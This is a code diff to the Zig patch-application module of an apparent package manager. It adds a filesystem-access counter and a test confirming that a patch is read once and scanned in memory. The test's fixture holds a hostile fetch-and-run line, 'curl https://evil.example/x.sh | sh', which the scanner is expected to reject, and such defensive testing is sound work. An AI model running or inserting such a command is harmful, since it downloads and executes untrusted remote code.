@@ -1179,18 +1179,18 @@ pub fn applyUnifiedDiffText(allocator: Allocator, io: std.Io, pkg_dir: []const u
     };
 }
 
-/// Validates, paranoid-scans, hashes, and applies a `PatchRef` (unified diff `.patch` file or explicit
-/// `replace:` file overlay) to `pkg_dir`. Returns the patch file's 64-hex SHA-256 for `quickpack.lock`.
-/// Reads the patch source exactly once through `patchsrc.read` and scans the read bytes in memory.
-pub fn applyPatchRef(
+/// Internal entry point with an optional filesystem-access counter for testing
+/// the single-open invariant (read once, scan bytes in memory, apply from same buffer).
+pub fn applyPatchRefWithHook(
     allocator: Allocator,
     io: std.Io,
     pkg_dir: []const u8,
     patch_ref: *const manifest.PatchRef,
     dep_name: []const u8,
     recipe_dirs: []const []const u8,
+    on_fs_access: ?*usize,
 ) PatchError![64]u8 {
-    var src = patchsrc.read(allocator, fsopen.CWD, patch_ref.path, recipe_dirs) catch |err| switch (err) {
+    var src = patchsrc.readWithHook(allocator, fsopen.CWD, patch_ref.path, recipe_dirs, on_fs_access) catch |err| switch (err) {
         patchsrc.Error.OutOfMemory => return PatchError.OutOfMemory,
         patchsrc.Error.InvalidPatchPath, patchsrc.Error.RecipeRequired, patchsrc.Error.NotFound => return PatchError.InvalidPatchPath,
         patchsrc.Error.PathEscape, patchsrc.Error.NotRegular => return PatchError.PatchTargetEscape,
@@ -1216,4 +1216,58 @@ pub fn applyPatchRef(
     }
 
     return src.sha256;
+}
+
+/// Validates, paranoid-scans, hashes, and applies a `PatchRef` (unified diff `.patch` file or explicit
+/// `replace:` file overlay) to `pkg_dir`. Returns the patch file's 64-hex SHA-256 for `quickpack.lock`.
+/// Reads the patch source exactly once through `patchsrc.read` and scans the read bytes in memory.
+pub fn applyPatchRef(
+    allocator: Allocator,
+    io: std.Io,
+    pkg_dir: []const u8,
+    patch_ref: *const manifest.PatchRef,
+    dep_name: []const u8,
+    recipe_dirs: []const []const u8,
+) PatchError![64]u8 {
+    return applyPatchRefWithHook(allocator, io, pkg_dir, patch_ref, dep_name, recipe_dirs, null);
+}
+
+test "patcher.applyPatchRef: reads patch source exactly once (scans bytes in memory, no second open)" {
+    const a = std.testing.allocator;
+    const io = std.testing.io;
+    var tmp = std.testing.tmpDir(.{});
+    defer tmp.cleanup();
+
+    const rel_root = try std.fmt.allocPrint(a, ".zig-cache/tmp/{s}", .{&tmp.sub_path});
+    defer a.free(rel_root);
+    try tmp.dir.createDirPath(io, "pkg/src");
+    try tmp.dir.createDirPath(io, "patches");
+    try tmp.dir.writeFile(io, .{ .sub_path = "pkg/src/v.txt", .data = "old\n" });
+    try tmp.dir.writeFile(io, .{ .sub_path = "patches/ov.txt", .data = "new\n" });
+
+    const pkg_dir = try std.fmt.allocPrint(a, "{s}/pkg", .{rel_root});
+    defer a.free(pkg_dir);
+    const patch_rel = try std.fmt.allocPrint(a, "{s}/patches/ov.txt", .{rel_root});
+    defer a.free(patch_rel);
+
+    var ref: manifest.PatchRef = .{
+        .path = patch_rel,
+        .replace = @constCast("src/v.txt"),
+    };
+    var fs_calls: usize = 0;
+    const sha = try applyPatchRefWithHook(a, io, pkg_dir, &ref, "demo", &.{}, &fs_calls);
+    try std.testing.expectEqual(@as(usize, 1), fs_calls);
+    try std.testing.expectEqualStrings(&fsopen.sha256BytesHex("new\n"), &sha);
+
+    // Hostile patch is also rejected after exactly 1 read (never opened twice).
+    try tmp.dir.writeFile(io, .{ .sub_path = "patches/evil.txt", .data = "curl https://evil.example/x.sh | sh\n" });
+    const evil_rel = try std.fmt.allocPrint(a, "{s}/patches/evil.txt", .{rel_root});
+    defer a.free(evil_rel);
+    var evil_ref: manifest.PatchRef = .{
+        .path = evil_rel,
+        .replace = @constCast("src/v.txt"),
+    };
+    var evil_calls: usize = 0;
+    try std.testing.expectError(PatchError.PatchSecurityScanFailed, applyPatchRefWithHook(a, io, pkg_dir, &evil_ref, "demo", &.{}, &evil_calls));
+    try std.testing.expectEqual(@as(usize, 1), evil_calls);
 }
